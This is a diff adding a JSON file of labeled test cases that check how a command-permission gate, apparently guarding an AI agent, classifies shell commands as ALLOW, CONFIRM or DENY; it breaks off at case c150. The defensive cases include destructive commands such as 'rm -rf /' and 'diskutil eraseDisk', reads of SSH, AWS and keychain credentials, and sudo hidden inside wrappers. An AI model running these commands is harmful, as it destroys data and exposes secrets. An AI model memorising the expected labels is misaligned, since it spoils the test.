@@ -1,0 +1,2090 @@
+{
+ "description": "Labeled deterministic command cases (H10). 'expect' is the most a careful reviewer would let run: ALLOW (runs unasked), CONFIRM (owner must approve this exact command), DENY (never runs). Placeholders: {work} granted root, {outside} a directory outside it, {home} the home directory, {suar} the suar executable. Scopes: read (READ only), write (READ and REVERSIBLE, no network), net (write plus network).",
+ "cases": [
+  {
+   "id": "c001",
+   "scope": "write",
+   "argv": [
+    "ls"
+   ],
+   "expect": "ALLOW",
+   "why": "reads inside the granted root",
+   "effect": "READ"
+  },
+  {
+   "id": "c002",
+   "scope": "write",
+   "argv": [
+    "ls",
+    "-la"
+   ],
+   "expect": "ALLOW",
+   "why": "reads inside the granted root",
+   "effect": "READ"
+  },
+  {
+   "id": "c003",
+   "scope": "write",
+   "argv": [
+    "cat",
+    "a.txt"
+   ],
+   "expect": "ALLOW",
+   "why": "reads inside the granted root",
+   "effect": "READ"
+  },
+  {
+   "id": "c004",
+   "scope": "write",
+   "argv": [
+    "head",
+    "-n",
+    "5",
+    "a.txt"
+   ],
+   "expect": "ALLOW",
+   "why": "reads inside the granted root",
+   "effect": "READ"
+  },
+  {
+   "id": "c005",
+   "scope": "write",
+   "argv": [
+    "tail",
+    "-n",
+    "5",
+    "a.txt"
+   ],
+   "expect": "ALLOW",
+   "why": "reads inside the granted root",
+   "effect": "READ"
+  },
+  {
+   "id": "c006",
+   "scope": "write",
+   "argv": [
+    "wc",
+    "-l",
+    "a.txt"
+   ],
+   "expect": "ALLOW",
+   "why": "reads inside the granted root",
+   "effect": "READ"
+  },
+  {
+   "id": "c007",
+   "scope": "write",
+   "argv": [
+    "file",
+    "a.txt"
+   ],
+   "expect": "ALLOW",
+   "why": "reads inside the granted root",
+   "effect": "READ"
+  },
+  {
+   "id": "c008",
+   "scope": "write",
+   "argv": [
+    "stat",
+    "a.txt"
+   ],
+   "expect": "ALLOW",
+   "why": "reads inside the granted root",
+   "effect": "READ"
+  },
+  {
+   "id": "c009",
+   "scope": "write",
+   "argv": [
+    "du",
+    "-sh",
+    "."
+   ],
+   "expect": "ALLOW",
+   "why": "reads inside the granted root",
+   "effect": "READ"
+  },
+  {
+   "id": "c010",
+   "scope": "write",
+   "argv": [
+    "shasum",
+    "-a",
+    "256",
+    "a.txt"
+   ],
+   "expect": "ALLOW",
+   "why": "reads inside the granted root",
+   "effect": "READ"
+  },
+  {
+   "id": "c011",
+   "scope": "write",
+   "argv": [
+    "md5",
+    "a.txt"
+   ],
+   "expect": "ALLOW",
+   "why": "reads inside the granted root",
+   "effect": "READ"
+  },
+  {
+   "id": "c012",
+   "scope": "write",
+   "argv": [
+    "cmp",
+    "a.txt",
+    "b.txt"
+   ],
+   "expect": "ALLOW",
+   "why": "reads inside the granted root",
+   "effect": "READ"
+  },
+  {
+   "id": "c013",
+   "scope": "write",
+   "argv": [
+    "diff",
+    "a.txt",
+    "b.txt"
+   ],
+   "expect": "ALLOW",
+   "why": "reads inside the granted root",
+   "effect": "READ"
+  },
+  {
+   "id": "c014",
+   "scope": "write",
+   "argv": [
+    "grep",
+    "-n",
+    "one",
+    "a.txt"
+   ],
+   "expect": "ALLOW",
+   "why": "reads inside the granted root",
+   "effect": "READ"
+  },
+  {
+   "id": "c015",
+   "scope": "write",
+   "argv": [
+    "sort",
+    "a.txt"
+   ],
+   "expect": "ALLOW",
+   "why": "reads inside the granted root",
+   "effect": "READ"
+  },
+  {
+   "id": "c016",
+   "scope": "write",
+   "argv": [
+    "uniq",
+    "a.txt"
+   ],
+   "expect": "ALLOW",
+   "why": "reads inside the granted root",
+   "effect": "READ"
+  },
+  {
+   "id": "c017",
+   "scope": "write",
+   "argv": [
+    "cut",
+    "-c1-3",
+    "a.txt"
+   ],
+   "expect": "ALLOW",
+   "why": "reads inside the granted root",
+   "effect": "READ"
+  },
+  {
+   "id": "c018",
+   "scope": "write",
+   "argv": [
+    "find",
+    ".",
+    "-name",
+    "*.txt"
+   ],
+   "expect": "ALLOW",
+   "why": "reads inside the granted root",
+   "effect": "READ"
+  },
+  {
+   "id": "c019",
+   "scope": "write",
+   "argv": [
+    "basename",
+    "{work}/a.txt"
+   ],
+   "expect": "ALLOW",
+   "why": "reads inside the granted root",
+   "effect": "READ"
+  },
+  {
+   "id": "c020",
+   "scope": "write",
+   "argv": [
+    "dirname",
+    "{work}/a.txt"
+   ],
+   "expect": "ALLOW",
+   "why": "reads inside the granted root",
+   "effect": "READ"
+  },
+  {
+   "id": "c021",
+   "scope": "write",
+   "argv": [
+    "/bin/ls",
+    "src"
+   ],
+   "expect": "ALLOW",
+   "why": "reads inside the granted root",
+   "effect": "READ"
+  },
+  {
+   "id": "c022",
+   "scope": "write",
+   "argv": [
+    "/bin/cat",
+    "{work}/a.txt"
+   ],
+   "expect": "ALLOW",
+   "why": "reads inside the granted root",
+   "effect": "READ"
+  },
+  {
+   "id": "c023",
+   "scope": "write",
+   "argv": [
+    "df",
+    "-h"
+   ],
+   "expect": "ALLOW",
+   "why": "reads public host facts or only echoes its arguments",
+   "effect": "READ"
+  },
+  {
+   "id": "c024",
+   "scope": "write",
+   "argv": [
+    "uname",
+    "-a"
+   ],
+   "expect": "ALLOW",
+   "why": "reads public host facts or only echoes its arguments",
+   "effect": "READ"
+  },
+  {
+   "id": "c025",
+   "scope": "write",
+   "argv": [
+    "sw_vers"
+   ],
+   "expect": "ALLOW",
+   "why": "reads public host facts or only echoes its arguments",
+   "effect": "READ"
+  },
+  {
+   "id": "c026",
+   "scope": "write",
+   "argv": [
+    "uptime"
+   ],
+   "expect": "ALLOW",
+   "why": "reads public host facts or only echoes its arguments",
+   "effect": "READ"
+  },
+  {
+   "id": "c027",
+   "scope": "write",
+   "argv": [
+    "which",
+    "ls"
+   ],
+   "expect": "ALLOW",
+   "why": "reads public host facts or only echoes its arguments",
+   "effect": "READ"
+  },
+  {
+   "id": "c028",
+   "scope": "write",
+   "argv": [
+    "true"
+   ],
+   "expect": "ALLOW",
+   "why": "reads public host facts or only echoes its arguments",
+   "effect": "READ"
+  },
+  {
+   "id": "c029",
+   "scope": "write",
+   "argv": [
+    "echo",
+    "hello"
+   ],
+   "expect": "ALLOW",
+   "why": "reads public host facts or only echoes its arguments",
+   "effect": "READ"
+  },
+  {
+   "id": "c030",
+   "scope": "write",
+   "argv": [
+    "printf",
+    "%s",
+    "hi"
+   ],
+   "expect": "ALLOW",
+   "why": "reads public host facts or only echoes its arguments",
+   "effect": "READ"
+  },
+  {
+   "id": "c031",
+   "scope": "write",
+   "argv": [
+    "pwd"
+   ],
+   "expect": "ALLOW",
+   "why": "reads public host facts or only echoes its arguments",
+   "effect": "READ"
+  },
+  {
+   "id": "c032",
+   "scope": "write",
+   "argv": [
+    "id"
+   ],
+   "expect": "ALLOW",
+   "why": "reads public host facts or only echoes its arguments",
+   "effect": "READ"
+  },
+  {
+   "id": "c033",
+   "scope": "write",
+   "argv": [
+    "whoami"
+   ],
+   "expect": "ALLOW",
+   "why": "reads public host facts or only echoes its arguments",
+   "effect": "READ"
+  },
+  {
+   "id": "c034",
+   "scope": "write",
+   "argv": [
+    "date"
+   ],
+   "expect": "ALLOW",
+   "why": "reads public host facts or only echoes its arguments",
+   "effect": "READ"
+  },
+  {
+   "id": "c035",
+   "scope": "write",
+   "argv": [
+    "sysctl",
+    "hw.memsize"
+   ],
+   "expect": "ALLOW",
+   "why": "reads public host facts or only echoes its arguments",
+   "effect": "READ"
+  },
+  {
+   "id": "c036",
+   "scope": "write",
+   "argv": [
+    "tr",
+    "a",
+    "b"
+   ],
+   "expect": "ALLOW",
+   "why": "reads public host facts or only echoes its arguments",
+   "effect": "READ"
+  },
+  {
+   "id": "c037",
+   "scope": "write",
+   "argv": [
+    "git",
+    "status"
+   ],
+   "expect": "ALLOW",
+   "why": "read-only git subcommand",
+   "effect": "READ"
+  },
+  {
+   "id": "c038",
+   "scope": "write",
+   "argv": [
+    "git",
+    "log",
+    "--oneline"
+   ],
+   "expect": "ALLOW",
+   "why": "read-only git subcommand",
+   "effect": "READ"
+  },
+  {
+   "id": "c039",
+   "scope": "write",
+   "argv": [
+    "git",
+    "diff"
+   ],
+   "expect": "ALLOW",
+   "why": "read-only git subcommand",
+   "effect": "READ"
+  },
+  {
+   "id": "c040",
+   "scope": "write",
+   "argv": [
+    "git",
+    "show",
+    "HEAD"
+   ],
+   "expect": "ALLOW",
+   "why": "read-only git subcommand",
+   "effect": "READ"
+  },
+  {
+   "id": "c041",
+   "scope": "write",
+   "argv": [
+    "git",
+    "ls-files"
+   ],
+   "expect": "ALLOW",
+   "why": "read-only git subcommand",
+   "effect": "READ"
+  },
+  {
+   "id": "c042",
+   "scope": "read",
+   "argv": [
+    "ls",
+    "-la"
+   ],
+   "expect": "ALLOW",
+   "why": "a read-only scope still allows reading its root",
+   "effect": "READ"
+  },
+  {
+   "id": "c043",
+   "scope": "read",
+   "argv": [
+    "cat",
+    "a.txt"
+   ],
+   "expect": "ALLOW",
+   "why": "a read-only scope still allows reading its root",
+   "effect": "READ"
+  },
+  {
+   "id": "c044",
+   "scope": "write",
+   "argv": [
+    "cat",
+    "{outside}/secret.txt"
+   ],
+   "expect": "CONFIRM",
+   "why": "names a path outside the granted root"
+  },
+  {
+   "id": "c045",
+   "scope": "write",
+   "argv": [
+    "ls",
+    "{outside}"
+   ],
+   "expect": "CONFIRM",
+   "why": "names a path outside the granted root"
+  },
+  {
+   "id": "c046",
+   "scope": "write",
+   "argv": [
+    "cat",
+    "../outside/secret.txt"
+   ],
+   "expect": "CONFIRM",
+   "why": "names a path outside the granted root"
+  },
+  {
+   "id": "c047",
+   "scope": "write",
+   "argv": [
+    "cat",
+    "/etc/passwd"
+   ],
+   "expect": "CONFIRM",
+   "why": "names a path outside the granted root"
+  },
+  {
+   "id": "c048",
+   "scope": "write",
+   "argv": [
+    "ls",
+    "/"
+   ],
+   "expect": "CONFIRM",
+   "why": "names a path outside the granted root"
+  },
+  {
+   "id": "c049",
+   "scope": "write",
+   "argv": [
+    "grep",
+    "-r",
+    "key",
+    "{home}"
+   ],
+   "expect": "CONFIRM",
+   "why": "names a path outside the granted root"
+  },
+  {
+   "id": "c050",
+   "scope": "write",
+   "argv": [
+    "find",
+    "{outside}",
+    "-name",
+    "x"
+   ],
+   "expect": "CONFIRM",
+   "why": "names a path outside the granted root"
+  },
+  {
+   "id": "c051",
+   "scope": "write",
+   "argv": [
+    "grep",
+    "--file={outside}/secret.txt",
+    "x",
+    "a.txt"
+   ],
+   "expect": "CONFIRM",
+   "why": "names a path outside the granted root"
+  },
+  {
+   "id": "c052",
+   "scope": "write",
+   "argv": [
+    "grep",
+    "-f{outside}/secret.txt",
+    "x",
+    "a.txt"
+   ],
+   "expect": "CONFIRM",
+   "why": "names a path outside the granted root"
+  },
+  {
+   "id": "c053",
+   "scope": "write",
+   "argv": [
+    "cat",
+    "src/../../outside/secret.txt"
+   ],
+   "expect": "CONFIRM",
+   "why": "names a path outside the granted root"
+  },
+  {
+   "id": "c054",
+   "scope": "write",
+   "argv": [
+    "cat",
+    "link-out"
+   ],
+   "expect": "CONFIRM",
+   "why": "names a path outside the granted root"
+  },
+  {
+   "id": "c055",
+   "scope": "write",
+   "argv": [
+    "wc",
+    "-l",
+    "{work}/../outside/secret.txt"
+   ],
+   "expect": "CONFIRM",
+   "why": "names a path outside the granted root"
+  },
+  {
+   "id": "c056",
+   "scope": "write",
+   "argv": [
+    "diff",
+    "a.txt",
+    "{outside}/secret.txt"
+   ],
+   "expect": "CONFIRM",
+   "why": "names a path outside the granted root"
+  },
+  {
+   "id": "c057",
+   "scope": "write",
+   "argv": [
+    "du",
+    "-sh",
+    "{home}"
+   ],
+   "expect": "CONFIRM",
+   "why": "names a path outside the granted root"
+  },
+  {
+   "id": "c058",
+   "scope": "write",
+   "argv": [
+    "cat",
+    "~/.ssh/id_ed25519"
+   ],
+   "expect": "CONFIRM",
+   "why": "names a credential file or store"
+  },
+  {
+   "id": "c059",
+   "scope": "write",
+   "argv": [
+    "cat",
+    ".env"
+   ],
+   "expect": "CONFIRM",
+   "why": "names a credential file or store"
+  },
+  {
+   "id": "c060",
+   "scope": "write",
+   "argv": [
+    "cat",
+    "id_rsa"
+   ],
+   "expect": "CONFIRM",
+   "why": "names a credential file or store"
+  },
+  {
+   "id": "c061",
+   "scope": "write",
+   "argv": [
+    "head",
+    "-n",
+    "1",
+    "~/.aws/credentials"
+   ],
+   "expect": "CONFIRM",
+   "why": "names a credential file or store"
+  },
+  {
+   "id": "c062",
+   "scope": "write",
+   "argv": [
+    "ls",
+    "~/Library/Keychains"
+   ],
+   "expect": "CONFIRM",
+   "why": "names a credential file or store"
+  },
+  {
+   "id": "c063",
+   "scope": "write",
+   "argv": [
+    "mkdir",
+    "newdir"
+   ],
+   "expect": "ALLOW",
+   "why": "a reversible change inside a root that grants reversible effects",
+   "effect": "REVERSIBLE"
+  },
+  {
+   "id": "c064",
+   "scope": "write",
+   "argv": [
+    "touch",
+    "new.txt"
+   ],
+   "expect": "ALLOW",
+   "why": "a reversible change inside a root that grants reversible effects",
+   "effect": "REVERSIBLE"
+  },
+  {
+   "id": "c065",
+   "scope": "write",
+   "argv": [
+    "git",
+    "add",
+    "a.txt"
+   ],
+   "expect": "ALLOW",
+   "why": "a reversible git change",
+   "effect": "REVERSIBLE"
+  },
+  {
+   "id": "c066",
+   "scope": "write",
+   "argv": [
+    "git",
+    "commit",
+    "-m",
+    "one"
+   ],
+   "expect": "ALLOW",
+   "why": "a reversible git change",
+   "effect": "REVERSIBLE"
+  },
+  {
+   "id": "c067",
+   "scope": "write",
+   "argv": [
+    "make"
+   ],
+   "expect": "ALLOW",
+   "why": "a build tool: runs project code, confined by the sandbox",
+   "effect": "REVERSIBLE"
+  },
+  {
+   "id": "c068",
+   "scope": "write",
+   "argv": [
+    "python3",
+    "-m",
+    "pytest"
+   ],
+   "expect": "ALLOW",
+   "why": "the test runner: runs project code, confined by the sandbox",
+   "effect": "REVERSIBLE"
+  },
+  {
+   "id": "c069",
+   "scope": "read",
+   "argv": [
+    "mkdir",
+    "newdir"
+   ],
+   "expect": "CONFIRM",
+   "why": "the scope grants reading only"
+  },
+  {
+   "id": "c070",
+   "scope": "read",
+   "argv": [
+    "touch",
+    "new.txt"
+   ],
+   "expect": "CONFIRM",
+   "why": "the scope grants reading only"
+  },
+  {
+   "id": "c071",
+   "scope": "read",
+   "argv": [
+    "git",
+    "add",
+    "a.txt"
+   ],
+   "expect": "CONFIRM",
+   "why": "the scope grants reading only"
+  },
+  {
+   "id": "c072",
+   "scope": "read",
+   "argv": [
+    "make"
+   ],
+   "expect": "CONFIRM",
+   "why": "the scope grants reading only"
+  },
+  {
+   "id": "c073",
+   "scope": "read",
+   "argv": [
+    "python3",
+    "-m",
+    "pytest"
+   ],
+   "expect": "CONFIRM",
+   "why": "the scope grants reading only"
+  },
+  {
+   "id": "c074",
+   "scope": "write",
+   "argv": [
+    "touch",
+    "{outside}/x"
+   ],
+   "expect": "CONFIRM",
+   "why": "names a path outside the granted root"
+  },
+  {
+   "id": "c075",
+   "scope": "write",
+   "argv": [
+    "mkdir",
+    "{outside}/d"
+   ],
+   "expect": "CONFIRM",
+   "why": "names a path outside the granted root"
+  },
+  {
+   "id": "c076",
+   "scope": "write",
+   "argv": [
+    "touch",
+    ".env"
+   ],
+   "expect": "CONFIRM",
+   "why": "writes a credential file"
+  },
+  {
+   "id": "c077",
+   "scope": "write",
+   "argv": [
+    "touch",
+    ".git/hooks/pre-commit"
+   ],
+   "expect": "CONFIRM",
+   "why": "plants code that git runs later"
+  },
+  {
+   "id": "c078",
+   "scope": "write",
+   "argv": [
+    "mkdir",
+    "~/.ssh/x"
+   ],
+   "expect": "CONFIRM",
+   "why": "writes into a credential store"
+  },
+  {
+   "id": "c079",
+   "scope": "write",
+   "argv": [
+    "rm",
+    "a.txt"
+   ],
+   "expect": "CONFIRM",
+   "why": "destroys data or processes and cannot be undone"
+  },
+  {
+   "id": "c080",
+   "scope": "write",
+   "argv": [
+    "rm",
+    "-rf",
+    "."
+   ],
+   "expect": "CONFIRM",
+   "why": "destroys data or processes and cannot be undone"
+  },
+  {
+   "id": "c081",
+   "scope": "write",
+   "argv": [
+    "rm",
+    "-rf",
+    "/"
+   ],
+   "expect": "CONFIRM",
+   "why": "destroys data or processes and cannot be undone"
+  },
+  {
+   "id": "c082",
+   "scope": "write",
+   "argv": [
+    "rm",
+    "-rf",
+    "{home}"
+   ],
+   "expect": "CONFIRM",
+   "why": "destroys data or processes and cannot be undone"
+  },
+  {
+   "id": "c083",
+   "scope": "write",
+   "argv": [
+    "rmdir",
+    "src"
+   ],
+   "expect": "CONFIRM",
+   "why": "destroys data or processes and cannot be undone"
+  },
+  {
+   "id": "c084",
+   "scope": "write",
+   "argv": [
+    "unlink",
+    "a.txt"
+   ],
+   "expect": "CONFIRM",
+   "why": "destroys data or processes and cannot be undone"
+  },
+  {
+   "id": "c085",
+   "scope": "write",
+   "argv": [
+    "dd",
+    "if=/dev/zero",
+    "of=a.txt"
+   ],
+   "expect": "CONFIRM",
+   "why": "destroys data or processes and cannot be undone"
+  },
+  {
+   "id": "c086",
+   "scope": "write",
+   "argv": [
+    "kill",
+    "1"
+   ],
+   "expect": "CONFIRM",
+   "why": "destroys data or processes and cannot be undone"
+  },
+  {
+   "id": "c087",
+   "scope": "write",
+   "argv": [
+    "killall",
+    "Finder"
+   ],
+   "expect": "CONFIRM",
+   "why": "destroys data or processes and cannot be undone"
+  },
+  {
+   "id": "c088",
+   "scope": "write",
+   "argv": [
+    "pkill",
+    "-f",
+    "x"
+   ],
+   "expect": "CONFIRM",
+   "why": "destroys data or processes and cannot be undone"
+  },
+  {
+   "id": "c089",
+   "scope": "write",
+   "argv": [
+    "/bin/rm",
+    "a.txt"
+   ],
+   "expect": "CONFIRM",
+   "why": "destroys data or processes and cannot be undone"
+  },
+  {
+   "id": "c090",
+   "scope": "write",
+   "argv": [
+    "diskutil",
+    "eraseDisk",
+    "APFS",
+    "x",
+    "disk9"
+   ],
+   "expect": "CONFIRM",
+   "why": "destroys data or processes and cannot be undone"
+  },
+  {
+   "id": "c091",
+   "scope": "write",
+   "argv": [
+    "git",
+    "reset",
+    "--hard"
+   ],
+   "expect": "CONFIRM",
+   "why": "destroys data or processes and cannot be undone"
+  },
+  {
+   "id": "c092",
+   "scope": "write",
+   "argv": [
+    "git",
+    "clean",
+    "-fd"
+   ],
+   "expect": "CONFIRM",
+   "why": "destroys data or processes and cannot be undone"
+  },
+  {
+   "id": "c093",
+   "scope": "write",
+   "argv": [
+    "git",
+    "checkout",
+    "."
+   ],
+   "expect": "CONFIRM",
+   "why": "destroys data or processes and cannot be undone"
+  },
+  {
+   "id": "c094",
+   "scope": "write",
+   "argv": [
+    "git",
+    "rebase",
+    "main"
+   ],
+   "expect": "CONFIRM",
+   "why": "destroys data or processes and cannot be undone"
+  },
+  {
+   "id": "c095",
+   "scope": "write",
+   "argv": [
+    "git",
+    "restore",
+    "a.txt"
+   ],
+   "expect": "CONFIRM",
+   "why": "destroys data or processes and cannot be undone"
+  },
+  {
+   "id": "c096",
+   "scope": "write",
+   "argv": [
+    "cp",
+    "a.txt",
+    "c.txt"
+   ],
+   "expect": "CONFIRM",
+   "why": "effect cannot be known from the arguments"
+  },
+  {
+   "id": "c097",
+   "scope": "write",
+   "argv": [
+    "mv",
+    "a.txt",
+    "c.txt"
+   ],
+   "expect": "CONFIRM",
+   "why": "effect cannot be known from the arguments"
+  },
+  {
+   "id": "c098",
+   "scope": "write",
+   "argv": [
+    "chmod",
+    "777",
+    "a.txt"
+   ],
+   "expect": "CONFIRM",
+   "why": "effect cannot be known from the arguments"
+  },
+  {
+   "id": "c099",
+   "scope": "write",
+   "argv": [
+    "ln",
+    "-s",
+    "/etc/passwd",
+    "link"
+   ],
+   "expect": "CONFIRM",
+   "why": "effect cannot be known from the arguments"
+  },
+  {
+   "id": "c100",
+   "scope": "write",
+   "argv": [
+    "tee",
+    "out.txt"
+   ],
+   "expect": "CONFIRM",
+   "why": "effect cannot be known from the arguments"
+  },
+  {
+   "id": "c101",
+   "scope": "write",
+   "argv": [
+    "sed",
+    "-i",
+    "",
+    "s/a/b/",
+    "a.txt"
+   ],
+   "expect": "CONFIRM",
+   "why": "effect cannot be known from the arguments"
+  },
+  {
+   "id": "c102",
+   "scope": "write",
+   "argv": [
+    "find",
+    ".",
+    "-delete"
+   ],
+   "expect": "CONFIRM",
+   "why": "effect cannot be known from the arguments"
+  },
+  {
+   "id": "c103",
+   "scope": "write",
+   "argv": [
+    "find",
+    ".",
+    "-exec",
+    "rm",
+    "{}",
+    ";"
+   ],
+   "expect": "CONFIRM",
+   "why": "effect cannot be known from the arguments"
+  },
+  {
+   "id": "c104",
+   "scope": "write",
+   "argv": [
+    "tar",
+    "-xf",
+    "a.tar"
+   ],
+   "expect": "CONFIRM",
+   "why": "effect cannot be known from the arguments"
+  },
+  {
+   "id": "c105",
+   "scope": "write",
+   "argv": [
+    "sqlite3",
+    "x.db",
+    ".tables"
+   ],
+   "expect": "CONFIRM",
+   "why": "effect cannot be known from the arguments"
+  },
+  {
+   "id": "c106",
+   "scope": "write",
+   "argv": [
+    "defaults",
+    "write",
+    "com.example.x",
+    "k",
+    "v"
+   ],
+   "expect": "CONFIRM",
+   "why": "effect cannot be known from the arguments"
+  },
+  {
+   "id": "c107",
+   "scope": "write",
+   "argv": [
+    "screencapture",
+    "shot.png"
+   ],
+   "expect": "CONFIRM",
+   "why": "effect cannot be known from the arguments"
+  },
+  {
+   "id": "c108",
+   "scope": "write",
+   "argv": [
+    "pbpaste"
+   ],
+   "expect": "CONFIRM",
+   "why": "effect cannot be known from the arguments"
+  },
+  {
+   "id": "c109",
+   "scope": "write",
+   "argv": [
+    "say",
+    "hello"
+   ],
+   "expect": "CONFIRM",
+   "why": "effect cannot be known from the arguments"
+  },
+  {
+   "id": "c110",
+   "scope": "write",
+   "argv": [
+    "git",
+    "init"
+   ],
+   "expect": "CONFIRM",
+   "why": "effect cannot be known from the arguments"
+  },
+  {
+   "id": "c111",
+   "scope": "write",
+   "argv": [
+    "git",
+    "config",
+    "user.name",
+    "x"
+   ],
+   "expect": "CONFIRM",
+   "why": "effect cannot be known from the arguments"
+  },
+  {
+   "id": "c112",
+   "scope": "write",
+   "argv": [
+    "git",
+    "-c",
+    "core.pager=less",
+    "log"
+   ],
+   "expect": "CONFIRM",
+   "why": "effect cannot be known from the arguments"
+  },
+  {
+   "id": "c113",
+   "scope": "write",
+   "argv": [
+    "softwareupdate",
+    "-i",
+    "-a"
+   ],
+   "expect": "CONFIRM",
+   "why": "effect cannot be known from the arguments"
+  },
+  {
+   "id": "c114",
+   "scope": "write",
+   "argv": [
+    "./tool"
+   ],
+   "expect": "CONFIRM",
+   "why": "effect cannot be known from the arguments"
+  },
+  {
+   "id": "c115",
+   "scope": "write",
+   "argv": [
+    "./ls"
+   ],
+   "expect": "CONFIRM",
+   "why": "effect cannot be known from the arguments"
+  },
+  {
+   "id": "c116",
+   "scope": "write",
+   "argv": [
+    "python3",
+    "script.py"
+   ],
+   "expect": "CONFIRM",
+   "why": "effect cannot be known from the arguments"
+  },
+  {
+   "id": "c117",
+   "scope": "write",
+   "argv": [
+    "python3",
+    "-m",
+    "http.server"
+   ],
+   "expect": "CONFIRM",
+   "why": "effect cannot be known from the arguments"
+  },
+  {
+   "id": "c118",
+   "scope": "write",
+   "argv": [
+    "sh",
+    "-c",
+    "ls"
+   ],
+   "expect": "CONFIRM",
+   "why": "runs code given as an argument"
+  },
+  {
+   "id": "c119",
+   "scope": "write",
+   "argv": [
+    "bash",
+    "-c",
+    "rm -rf ~"
+   ],
+   "expect": "CONFIRM",
+   "why": "runs code given as an argument"
+  },
+  {
+   "id": "c120",
+   "scope": "write",
+   "argv": [
+    "zsh",
+    "-c",
+    "ls"
+   ],
+   "expect": "CONFIRM",
+   "why": "runs code given as an argument"
+  },
+  {
+   "id": "c121",
+   "scope": "write",
+   "argv": [
+    "env",
+    "ls"
+   ],
+   "expect": "CONFIRM",
+   "why": "runs code given as an argument"
+  },
+  {
+   "id": "c122",
+   "scope": "write",
+   "argv": [
+    "xargs",
+    "rm"
+   ],
+   "expect": "CONFIRM",
+   "why": "runs code given as an argument"
+  },
+  {
+   "id": "c123",
+   "scope": "write",
+   "argv": [
+    "nohup",
+    "sleep",
+    "100"
+   ],
+   "expect": "CONFIRM",
+   "why": "runs code given as an argument"
+  },
+  {
+   "id": "c124",
+   "scope": "write",
+   "argv": [
+    "python3",
+    "-c",
+    "print(1)"
+   ],
+   "expect": "CONFIRM",
+   "why": "runs code given as an argument"
+  },
+  {
+   "id": "c125",
+   "scope": "write",
+   "argv": [
+    "perl",
+    "-e",
+    "unlink 'a.txt'"
+   ],
+   "expect": "CONFIRM",
+   "why": "runs code given as an argument"
+  },
+  {
+   "id": "c126",
+   "scope": "write",
+   "argv": [
+    "ruby",
+    "-e",
+    "puts 1"
+   ],
+   "expect": "CONFIRM",
+   "why": "runs code given as an argument"
+  },
+  {
+   "id": "c127",
+   "scope": "write",
+   "argv": [
+    "awk",
+    "BEGIN{system(\"id\")}"
+   ],
+   "expect": "CONFIRM",
+   "why": "runs code given as an argument"
+  },
+  {
+   "id": "c128",
+   "scope": "write",
+   "argv": [
+    "osascript",
+    "-e",
+    "tell application \"Finder\" to quit"
+   ],
+   "expect": "CONFIRM",
+   "why": "runs code given as an argument"
+  },
+  {
+   "id": "c129",
+   "scope": "write",
+   "argv": [
+    "open",
+    "https://example.com"
+   ],
+   "expect": "CONFIRM",
+   "why": "runs code given as an argument"
+  },
+  {
+   "id": "c130",
+   "scope": "write",
+   "argv": [
+    "launchctl",
+    "list"
+   ],
+   "expect": "CONFIRM",
+   "why": "runs code given as an argument"
+  },
+  {
+   "id": "c131",
+   "scope": "write",
+   "argv": [
+    "crontab",
+    "-l"
+   ],
+   "expect": "CONFIRM",
+   "why": "runs code given as an argument"
+  },
+  {
+   "id": "c132",
+   "scope": "write",
+   "argv": [
+    "sudo",
+    "ls"
+   ],
+   "expect": "DENY",
+   "why": "privilege escalation, security control or credential store: never allowed"
+  },
+  {
+   "id": "c133",
+   "scope": "write",
+   "argv": [
+    "sudo",
+    "-n",
+    "true"
+   ],
+   "expect": "DENY",
+   "why": "privilege escalation, security control or credential store: never allowed"
+  },
+  {
+   "id": "c134",
+   "scope": "write",
+   "argv": [
+    "su",
+    "root"
+   ],
+   "expect": "DENY",
+   "why": "privilege escalation, security control or credential store: never allowed"
+  },
+  {
+   "id": "c135",
+   "scope": "write",
+   "argv": [
+    "/usr/bin/sudo",
+    "id"
+   ],
+   "expect": "DENY",
+   "why": "privilege escalation, security control or credential store: never allowed"
+  },
+  {
+   "id": "c136",
+   "scope": "write",
+   "argv": [
+    "/usr/bin/SUDO",
+    "-n",
+    "true"
+   ],
+   "expect": "DENY",
+   "why": "privilege escalation, security control or credential store: never allowed"
+  },
+  {
+   "id": "c137",
+   "scope": "write",
+   "argv": [
+    "security",
+    "find-generic-password",
+    "-s",
+    "x"
+   ],
+   "expect": "DENY",
+   "why": "privilege escalation, security control or credential store: never allowed"
+  },
+  {
+   "id": "c138",
+   "scope": "write",
+   "argv": [
+    "/usr/bin/Security",
+    "dump-keychain"
+   ],
+   "expect": "DENY",
+   "why": "privilege escalation, security control or credential store: never allowed"
+  },
+  {
+   "id": "c139",
+   "scope": "write",
+   "argv": [
+    "csrutil",
+    "status"
+   ],
+   "expect": "DENY",
+   "why": "privilege escalation, security control or credential store: never allowed"
+  },
+  {
+   "id": "c140",
+   "scope": "write",
+   "argv": [
+    "spctl",
+    "--master-disable"
+   ],
+   "expect": "DENY",
+   "why": "privilege escalation, security control or credential store: never allowed"
+  },
+  {
+   "id": "c141",
+   "scope": "write",
+   "argv": [
+    "tccutil",
+    "reset",
+    "All"
+   ],
+   "expect": "DENY",
+   "why": "privilege escalation, security control or credential store: never allowed"
+  },
+  {
+   "id": "c142",
+   "scope": "write",
+   "argv": [
+    "nvram",
+    "-p"
+   ],
+   "expect": "DENY",
+   "why": "privilege escalation, security control or credential store: never allowed"
+  },
+  {
+   "id": "c143",
+   "scope": "write",
+   "argv": [
+    "env",
+    "sudo",
+    "ls"
+   ],
+   "expect": "DENY",
+   "why": "privilege escalation, security control or credential store: never allowed"
+  },
+  {
+   "id": "c144",
+   "scope": "write",
+   "argv": [
+    "env",
+    "/usr/bin/sudo",
+    "id"
+   ],
+   "expect": "DENY",
+   "why": "privilege escalation, security control or credential store: never allowed"
+  },
+  {
+   "id": "c145",
+   "scope": "write",
+   "argv": [
+    "sh",
+    "-c",
+    "sudo rm -rf /"
+   ],
+   "expect": "DENY",
+   "why": "privilege escalation, security control or credential store: never allowed"
+  },
+  {
+   "id": "c146",
+   "scope": "write",
+   "argv": [
+    "bash",
+    "-c",
+    "echo hi; sudo id"
+   ],
+   "expect": "DENY",
+   "why": "privilege escalation, security control or credential store: never allowed"
+  },
+  {
+   "id": "c147",
+   "scope": "write",
+   "argv": [
+    "zsh",
+    "-c",
+    "true && sudo id"
+   ],
+   "expect": "DENY",
+   "why": "privilege escalation, security control or credential store: never allowed"
+  },
+  {
+   "id": "c148",
+   "scope": "write",
+   "argv": [
+    "xargs",
+    "sudo"
+   ],
+   "expect": "DENY",
+   "why": "privilege escalation, security control or credential store: never allowed"
+  },
+  {
+   "id": "c149",
+   "scope": "write",
+   "argv": [
+    "nohup",
+    "sudo",
+    "id"
+   ],
+   "expect": "DENY",
+   "why": "privilege escalation, security control or credential store: never allowed"
+  },
+  {
+   "id": "c150",
+   "scope": "write",
+   "argv": [
+    "command",
+    "sudo",
+    "id"
+   ],
